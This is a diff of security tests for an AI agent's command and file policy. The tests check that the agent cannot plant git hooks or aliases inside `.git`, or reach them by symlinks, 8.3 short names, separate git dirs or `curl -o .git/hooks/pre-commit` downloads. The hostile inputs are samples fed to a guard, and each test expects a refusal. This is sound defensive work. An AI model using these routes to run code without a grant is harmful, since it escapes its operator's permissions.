@@ -19,7 +19,7 @@ from pathlib import Path
 
 import pytest
 
-from tests.test_command_policy import GIT_ALLOWED, GIT_REFUSED
+from tests.test_command_policy import GIT_ALLOWED, GIT_NAMES, GIT_REFUSED
 from tests.test_phase1_reliability import load_agent_module
 from tests.wire import SigningPeer
 
@@ -1235,6 +1235,14 @@ class TestCommandPolicyMirror:
                       "GIT_CONFIG_REFUSED_SUFFIXES", "GIT_REFUSED_VALUE_PREFIXES"):
             assert getattr(laptop.mod, rules) == getattr(command_policy, rules), rules
 
+    def test_gits_directory_is_named_alike(self, laptop):
+        from jarvis.security import command_policy
+
+        for param in GIT_NAMES:
+            argument, names_git = param.values
+            assert laptop.mod._names_git_internals(argument) is names_git, argument
+            assert command_policy.names_git_internals(argument) is names_git, argument
+
 
 class TestGitOnTheLaptop:
     """P. The table the Backend is judged by, through the real agent: what
@@ -1590,6 +1598,233 @@ class TestTheAgentsOwnDirectoryIsUnreachable:
         assert code == 1
         assert "own directory" in capsys.readouterr().out
         assert laptop.mod.load_policy()["roots"] == []
+
+
+# ─────────────────────────────────────────────────────────────────────────────
+# `.git` is git's own: the agent changes nothing inside it
+# ─────────────────────────────────────────────────────────────────────────────
+
+NOOP_HOOK = "#!/bin/sh\n:\n"
+
+
+def _git(*args: str, cwd: Path) -> str:
+    """The test's own git call — never through the agent."""
+    done = subprocess.run(["git", *args], cwd=str(cwd), capture_output=True, text=True, errors="replace")
+    assert done.returncode == 0, (args, done.stdout, done.stderr)
+    return done.stdout.strip()
+
+
+def _repo_at(folder: Path, *init_args: str) -> Path:
+    """A real repository, with its identity set, ready to commit."""
+    folder.mkdir(parents=True, exist_ok=True)
+    _git("init", "-q", *init_args, str(folder), cwd=folder)
+    _git("config", "user.name", "Test", cwd=folder)
+    _git("config", "user.email", "test@example.invalid", cwd=folder)
+    return folder
+
+
+def _git_dir_of(work_tree: Path) -> Path:
+    """Where git keeps this work tree's own directory (it is not always
+    named `.git`, and not always inside the work tree)."""
+    return Path(_git("rev-parse", "--absolute-git-dir", cwd=work_tree))
+
+
+def _arm_pre_commit(work_tree: Path) -> Path:
+    """A harmless `pre-commit` hook, in place and executable: overwriting it
+    is then all a planted hook needs — on POSIX too, where a file the agent
+    writes is not executable."""
+    hook = _git_dir_of(work_tree) / "hooks" / "pre-commit"
+    hook.write_text(NOOP_HOOK, encoding="utf-8")
+    if sys.platform != "win32":
+        hook.chmod(0o755)
+    return hook
+
+
+def _hook_that_writes(marker: Path) -> str:
+    return f"#!/bin/sh\nprintf ran > '{marker.as_posix()}'\n"
+
+
+def _short_name(path: Path) -> "str | None":
+    """Windows' 8.3 name for `path` — `.git` is `GIT~1` where the volume makes
+    one: a second name for the same directory. None elsewhere, or when it has none."""
+    if sys.platform != "win32":
+        return None
+    import ctypes
+
+    buffer = ctypes.create_unicode_buffer(1024)
+    found = ctypes.windll.kernel32.GetShortPathNameW(str(path), buffer, len(buffer))
+    return Path(buffer.value).name if found else None
+
+
+class TestGitOwnDirectoryIsProtected:
+    """`git` is allow-listed without `run_code`, and git runs what it finds
+    in `.git/` — a hook on the next commit, an alias, a pager. So
+    `file_write .git/hooks/pre-commit` and a later `git commit` on the agent
+    channel was code execution with no grant, and the planted hook fired for
+    the laptop user too."""
+
+    @pytest.fixture()
+    def repo(self, laptop, tmp_path) -> Path:
+        repo = _repo_at(tmp_path / "repo")
+        assert laptop.cli("--allow", str(tmp_path)) == 0
+        _arm_pre_commit(repo)
+        return repo
+
+    async def test_a_hook_cannot_be_planted_and_a_later_commit_runs_nothing_planted(
+        self, laptop, repo, tmp_path
+    ):
+        marker = tmp_path / "hook-ran.txt"
+        hook = repo / ".git" / "hooks" / "pre-commit"
+
+        written = await laptop.ask("file_write", path=str(hook), content=_hook_that_writes(marker))
+
+        assert written["success"] is False, written
+        assert written["error_type"] == "protected_path", written
+        assert hook.read_text(encoding="utf-8") == NOOP_HOOK  # untouched
+        committed = await laptop.ask("execute", **_agent_frame(
+            ["git", "commit", "--allow-empty", "-m", "x"], cwd=repo,
+        ))
+        assert committed["success"] is True, committed
+        assert not marker.exists()
+        (refused,) = [row for row in laptop.audit() if row["event"] == "file_refused"]
+        assert (refused["operation"], refused["error_type"]) == ("file_write", "protected_path")
+
+    async def test_the_configuration_is_neither_written_nor_read(self, laptop, repo):
+        """A remote URL in `.git/config` can carry a token; an alias in it runs."""
+        config = repo / ".git" / "config"
+        before = config.read_text(encoding="utf-8")
+
+        written = await laptop.ask("file_write", path=str(config), content="[alias]\nx = !whoami\n")
+        read = await laptop.ask("file_read", path=str(config))
+
+        assert written["error_type"] == "protected_path", written
+        assert config.read_text(encoding="utf-8") == before
+        assert read["success"] is False and read["error_type"] == "protected_path", read
+        assert read["content"] == ""
+        # The rest of `.git` can still be read.
+        head = await laptop.ask("file_read", path=str(repo / ".git" / "HEAD"))
+        assert head["success"] is True and "ref:" in head["content"], head
+
+    async def test_a_new_or_nested_git_directory_is_not_created_either(self, laptop, repo):
+        for target in (repo / "sub" / ".git" / "hooks" / "pre-commit", repo / ".git", repo / "nested" / ".GIT" / "x"):
+            written = await laptop.ask("file_write", path=str(target), content="x")
+            assert written["error_type"] == "protected_path", (target, written)
+        assert not (repo / "sub").exists() and not (repo / "nested").exists()
+        # A name that merely starts with `.git` is an ordinary file.
+        ok = await laptop.ask("file_write", path=str(repo / ".gitignore"), content="x\n")
+        assert ok["success"] is True, ok
+
+    async def test_a_linked_worktree_follows_its_git_file(self, laptop, tmp_path):
+        """A linked work tree keeps its git directory elsewhere and a `.git`
+        FILE in the work tree that says where (`gitdir: …`)."""
+        main = _repo_at(tmp_path / "main")
+        _arm_pre_commit(main)
+        _git("commit", "-q", "--allow-empty", "-m", "init", cwd=main)
+        linked = tmp_path / "linked"
+        _git("worktree", "add", "-q", "-b", "side", str(linked), cwd=main)
+        assert (linked / ".git").is_file()
+        assert laptop.cli("--allow", str(tmp_path)) == 0
+
+        refused = await laptop.ask("file_write", path=str(_git_dir_of(linked) / "hooks" / "pre-commit"), content="x")
+        assert refused["error_type"] == "protected_path", refused
+        refused = await laptop.ask("file_write", path=str(linked / ".git"), content="gitdir: /elsewhere\n")
+        assert refused["error_type"] == "protected_path", refused
+        # The work tree's own files are not git's.
+        ok = await laptop.ask("file_write", path=str(linked / "notes.txt"), content="x")
+        assert ok["success"] is True, ok
+
+    async def test_a_separate_git_dir_is_followed_too(self, laptop, tmp_path):
+        """`git init --separate-git-dir=<dir>`: the `.git` FILE points at a
+        directory that is not named `.git` at all — and a hook there fires
+        just the same."""
+        sep = tmp_path / "sep"
+        sep.mkdir()
+        work = _repo_at(sep / "wt", f"--separate-git-dir={sep / 'gitdata'}")
+        assert (work / ".git").is_file()
+        assert laptop.cli("--allow", str(tmp_path)) == 0
+        hook = _arm_pre_commit(work)
+        assert ".git" not in hook.parts and os.path.normcase(str(hook)).endswith(os.path.normcase("gitdata/hooks/pre-commit"))
+        marker = tmp_path / "hook-ran.txt"
+
+        written = await laptop.ask("file_write", path=str(hook), content=_hook_that_writes(marker))
+
+        assert written["success"] is False and written["error_type"] == "protected_path", written
+        assert hook.read_text(encoding="utf-8") == NOOP_HOOK
+        committed = await laptop.ask("execute", **_agent_frame(
+            ["git", "commit", "--allow-empty", "-m", "x"], cwd=work,
+        ))
+        assert committed["success"] is True, committed
+        assert not marker.exists()
+        # And the same for a command: its cwd, and a relative name against it.
+        inside = await laptop.ask("execute", **_agent_frame(["git", "status"], cwd=sep / "gitdata" / "hooks"))
+        assert inside["error_type"] == "protected_path", inside
+        relative = await laptop.ask("execute", **_agent_frame(["curl", "-o", "../gitdata/hooks/pre-commit", "https://h/x"], cwd=work))
+        assert relative["error_type"] == "protected_path", relative
+
+    async def test_no_agent_command_runs_inside_git_or_names_it(self, laptop, repo, no_spawn):
+        in_git = await laptop.ask("execute", **_agent_frame(["git", "status"], cwd=repo / ".git"))
+        assert in_git["error_type"] == "protected_path", in_git
+
+        hook = str(repo / ".git" / "hooks" / "pre-commit")
+        for argv in (["curl", "-o", hook, "https://h/x"], ["wget", "-O", ".git/config", "https://h/x"]):
+            result = await laptop.ask("execute", **_agent_frame(argv, cwd=repo))
+            assert result["error_type"] == "protected_path", (argv, result)
+
+    async def test_attached_and_assigned_names_are_judged_too(self, laptop, repo, no_spawn):
+        """A short option takes its value attached, a long one after `=`:
+        neither has the name at a boundary, and each is a way into `.git`."""
+        for argv in (
+            ["curl", "-o.git/hooks/pre-commit", "https://h/x"],
+            ["wget", "-O", ".git/config", "https://h/x"],
+            ["git", "log", "--output=.git/HEAD"],
+        ):
+            result = await laptop.ask("execute", **_agent_frame(argv, cwd=repo))
+            assert result["error_type"] == "protected_path", (argv, result)
+
+        refused = [row for row in laptop.audit() if row["event"] == "command_refused"]
+        assert {row["error_type"] for row in refused} == {"protected_path"} and len(refused) == 3
+        assert ".git" in refused[0]["argv"][1]  # what was asked, in the trail
+
+    async def test_another_name_for_the_same_directory_is_judged_by_where_it_leads(self, laptop, repo):
+        """A link inside the root (`githooks` -> `.git\\hooks`), and Windows'
+        8.3 name for `.git` (`GIT~1`): neither path says `.git`; where it
+        leads is what counts, and the real path says it."""
+        link = repo / "githooks"
+        if _make_link(link, repo / ".git" / "hooks"):
+            via_link = await laptop.ask("file_write", path=str(link / "pre-commit"), content="x")
+            assert via_link["error_type"] == "protected_path", via_link
+        short = _short_name(repo / ".git")
+        if short and short != ".git":
+            via_short = await laptop.ask("file_write", path=str(repo / short / "hooks" / "pre-commit"), content="x")
+            assert via_short["error_type"] == "protected_path", via_short
+            as_argument = await laptop.ask("execute", **_agent_frame(
+                ["curl", "-o", f"{short}/hooks/pre-commit", "https://h/x"], cwd=repo,
+            ))
+            assert as_argument["error_type"] == "protected_path", as_argument
+        assert (repo / ".git" / "hooks" / "pre-commit").read_text(encoding="utf-8") == NOOP_HOOK
+
+    async def test_a_search_does_not_hand_over_the_configuration(self, laptop, repo):
+        """Search results carry lines; a line of `.git/config` is the read
+        that was just refused."""
+        _git("config", "remote.origin.url", "https://user:" + "TOKEN" + "-SECRET@example.invalid/repo.git", cwd=repo)
+
+        direct = await laptop.ask("file_search", path=str(repo / ".git" / "config"), query="url")
+        assert direct["error_type"] == "protected_path", direct
+        around = await laptop.ask("file_search", path=str(repo), query="TOKEN" + "-SECRET")
+        assert around["success"] is True, around
+        assert not [hit for hit in around["results"] if "SECRET" in hit["content"]], around["results"]
+        assert not [hit for hit in around["results"] if os.path.normcase(hit["file"]).endswith(os.path.normcase(".git/config"))]
+
+    async def test_the_manual_terminal_is_not_affected(self, laptop, repo):
+        laptop.cli("--grant", "manual_terminal")
+
+        typed = await laptop.ask(
+            "execute", origin="human", cwd=str(repo),
+            command="echo typed > .git" + os.sep + "hooks" + os.sep + "from-the-user.txt",
+        )
+
+        assert typed["success"] is True, typed
+        assert (repo / ".git" / "hooks" / "from-the-user.txt").read_text(encoding="utf-8").strip() == "typed"
 
 
 # ─────────────────────────────────────────────────────────────────────────────
